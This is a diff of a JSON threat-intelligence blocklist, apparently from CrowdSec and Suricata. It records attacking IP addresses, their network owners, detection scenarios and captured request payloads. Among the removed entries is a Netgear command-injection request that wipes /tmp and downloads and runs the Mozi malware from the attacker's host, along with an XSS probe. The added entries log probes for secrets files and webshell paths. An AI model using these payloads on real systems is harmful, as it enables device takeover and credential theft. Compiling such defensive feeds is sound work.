@@ -1,124 +1,13 @@
 {
-  "generated_at": "2027-01-01T13:00:00Z",
+  "generated_at": "2027-01-02T01:00:00Z",
   "ttl_days": 7,
   "scope": "crowdsec",
   "counts": {
-    "total": 56,
-    "v4": 56,
+    "total": 57,
+    "v4": 57,
     "v6": 0
   },
   "items": [
-    {
-      "ip": "159.203.113.79",
-      "family": "v4",
-      "first_seen": "2026-12-26T00:00:00Z",
-      "last_seen": "2026-12-26T00:00:00Z",
-      "scenarios": [
-        "crowdsec/http-dos-swithcing-ua",
-        "crowdsec/http-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "159.203.112.0/20",
-      "payloads": [
-        "HEAD /site1/",
-        "HEAD /blog/",
-        "HEAD /portal/",
-        "HEAD /media/",
-        "HEAD /v2/",
-        "HEAD /wordpress/",
-        "HEAD /cms/",
-        "HEAD /news/",
-        "HEAD /",
-        "HEAD /site/",
-        "HEAD /us/",
-        "HEAD /store/"
-      ]
-    },
-    {
-      "ip": "20.14.88.130",
-      "family": "v4",
-      "first_seen": "2026-12-25T19:00:00Z",
-      "last_seen": "2026-12-25T19:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "20.0.0.0/11",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /owa/auth/logon.aspx"
-      ]
-    },
-    {
-      "ip": "203.101.186.151",
-      "family": "v4",
-      "first_seen": "2026-12-25T19:00:00Z",
-      "last_seen": "2026-12-25T19:00:00Z",
-      "scenarios": [
-        "crowdsec/http-cve-probing",
-        "crowdsec/netgear_rce",
-        "suricata/SERVER-WEBAPP Netgear DGN1000 series routers authentication bypass attempt"
-      ],
-      "sources": [
-        "crowdsec",
-        "suricata"
-      ],
-      "asn": "9541",
-      "asn_name": "CYBERNET-AP - Cyber Internet Services (Pvt) Ltd.",
-      "asn_prefix": "203.101.186.0/24",
-      "payloads": [
-        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*&wget+http://203.101.186.151:35868/Mozi.m+-O+/tmp/netgear&sh+netgear&curpath=/&currentsetting.htm=1",
-        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://203.101.186.151:35868/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1"
-      ]
-    },
-    {
-      "ip": "82.230.204.228",
-      "family": "v4",
-      "first_seen": "2026-12-25T18:00:00Z",
-      "last_seen": "2026-12-25T18:00:00Z",
-      "scenarios": [
-        "crowdsec/Enabling body inspection"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "12322",
-      "asn_name": "PROXAD Free SAS",
-      "asn_prefix": "82.230.192.0/19"
-    },
-    {
-      "ip": "217.69.10.232",
-      "family": "v4",
-      "first_seen": "2026-12-25T16:00:00Z",
-      "last_seen": "2026-12-25T17:00:00Z",
-      "scenarios": [
-        "crowdsec/CVE-2024-0012",
-        "crowdsec/http-cve-probing",
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "20473",
-      "asn_name": "AS-VULTR - The Constant Company, LLC",
-      "asn_prefix": "217.69.0.0/20",
-      "payloads": [
-        "GET /global-protect/portal/images/3NyON2lLzmYETYaa4646HPFprzZ.txt",
-        "GET /global-protect/login.esp",
-        "GET /php/ztp_gate.php/.js.map",
-        "GET /global-protect/login.esp?user=j%22&-alert(1)-%22x"
-      ]
-    },
     {
       "ip": "216.218.206.69",
       "family": "v4",
@@ -1327,6 +1216,190 @@
       "asn": "19151",
       "asn_name": "BBO-1 - BroadbandONE, LLC",
       "asn_prefix": "66.216.0.0/18",
+      "payloads": [
+        "GET /",
+        "GET /dashboard",
+        "GET /admin",
+        "GET /users",
+        "GET /tickets",
+        "GET /orders",
+        "GET /products",
+        "GET /news",
+        "GET /blog",
+        "GET /events",
+        "GET /posts"
+      ]
+    },
+    {
+      "ip": "136.80.210.157",
+      "family": "v4",
+      "first_seen": "2027-01-01T23:00:00Z",
+      "last_seen": "2027-01-01T23:00:00Z",
+      "scenarios": [
+        "crowdsec/http-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "396982",
+      "asn_name": "GOOGLE-CLOUD-PLATFORM - Google LLC",
+      "asn_prefix": "136.80.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ],
+      "payloads": [
+        "GET /",
+        "GET /firebase-config.json",
+        "GET /openapi.json",
+        "GET /config.json",
+        "GET /robots.txt",
+        "GET /sitemap.xml",
+        "GET /.vite/manifest.json",
+        "GET /.env",
+        "GET /api/v1/config",
+        "GET /api/config",
+        "GET /.well-known/openid-configuration"
+      ]
+    },
+    {
+      "ip": "163.172.105.13",
+      "family": "v4",
+      "first_seen": "2027-01-01T23:00:00Z",
+      "last_seen": "2027-01-01T23:00:00Z",
+      "scenarios": [
+        "crowdsec/http-technology-probing",
+        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
+      ],
+      "sources": [
+        "crowdsec",
+        "suricata"
+      ],
+      "asn": "12876",
+      "asn_prefix": "163.172.0.0/16",
+      "payloads": [
+        "GET /info.php",
+        "GET /phpinfo.php"
+      ]
+    },
+    {
+      "ip": "168.62.38.95",
+      "family": "v4",
+      "first_seen": "2027-01-01T22:00:00Z",
+      "last_seen": "2027-01-01T22:00:00Z",
+      "scenarios": [
+        "crowdsec/http-admin-interface-probing",
+        "crowdsec/http-backdoors-attempts",
+        "crowdsec/http-crawl-non_statics",
+        "crowdsec/http-probing",
+        "crowdsec/http-wordpress-scan"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "168.62.0.0/15",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /wp-content/themes/xSNppip.php",
+        "GET /czq.php?p=",
+        "GET /indwx.php",
+        "GET /adminfuns.php",
+        "GET /adminner.php",
+        "GET /blog/wp-login.php",
+        "GET /ws.php",
+        "GET /1.php",
+        "GET /wp-content/plugins/hellopress/wp_filemanager.php",
+        "GET /wp-content/plugins/pnqonpe/index.php",
+        "GET /wp-Iogin.php",
+        "GET /wp-content/themes/index.php",
+        "GET /this_is_a_new_hello_world.php",
+        "GET /congeree.php",
+        "GET /multirole.php?p=",
+        "GET /wpas.php",
+        "GET /tinyfilemanager.php?p=",
+        "GET /king.php",
+        "GET /mifta.php",
+        "GET /core.php"
+      ]
+    },
+    {
+      "ip": "172.177.101.134",
+      "family": "v4",
+      "first_seen": "2027-01-01T21:00:00Z",
+      "last_seen": "2027-01-01T21:00:00Z",
+      "scenarios": [
+        "crowdsec/http-admin-interface-probing",
+        "crowdsec/http-crawl-non_statics",
+        "crowdsec/http-probing",
+        "crowdsec/http-wordpress-scan"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "172.160.0.0/11",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /wp-sbbx.php",
+        "GET /wp-as.php",
+        "GET /goods.php",
+        "GET /tinyfilemanager.php?p=",
+        "GET /wp_blog_foo.php",
+        "GET /azd1d.php",
+        "GET /xml-file.php",
+        "GET /adminfuns.php",
+        "GET /admin.php",
+        "GET /wp-content/plugins/hellopress/wp_filemanager.php",
+        "GET /this_is_a_new_hello_world.php",
+        "GET /ppp.php",
+        "GET /destek.php",
+        "GET /jsonr.php",
+        "GET /hbypass.php",
+        "GET /mp4.php",
+        "GET /mmro.php",
+        "GET /congac.php",
+        "GET /cost.php",
+        "GET /ultradybbuks.php?p="
+      ]
+    },
+    {
+      "ip": "80.13.153.140",
+      "family": "v4",
+      "first_seen": "2027-01-01T17:00:00Z",
+      "last_seen": "2027-01-01T17:00:00Z",
+      "scenarios": [
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "3215",
+      "asn_name": "AS3215 Orange S.A.",
+      "asn_prefix": "80.13.0.0/16",
+      "payloads": [
+        "GET /owa/auth/logon.aspx"
+      ]
+    },
+    {
+      "ip": "162.35.164.77",
+      "family": "v4",
+      "first_seen": "2027-01-01T15:00:00Z",
+      "last_seen": "2027-01-01T15:00:00Z",
+      "scenarios": [
+        "crowdsec/http-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "19318",
+      "asn_name": "IS-AS-1 - Interserver, Inc",
+      "asn_prefix": "162.35.160.0/19",
       "payloads": [
         "GET /",
         "GET /dashboard",
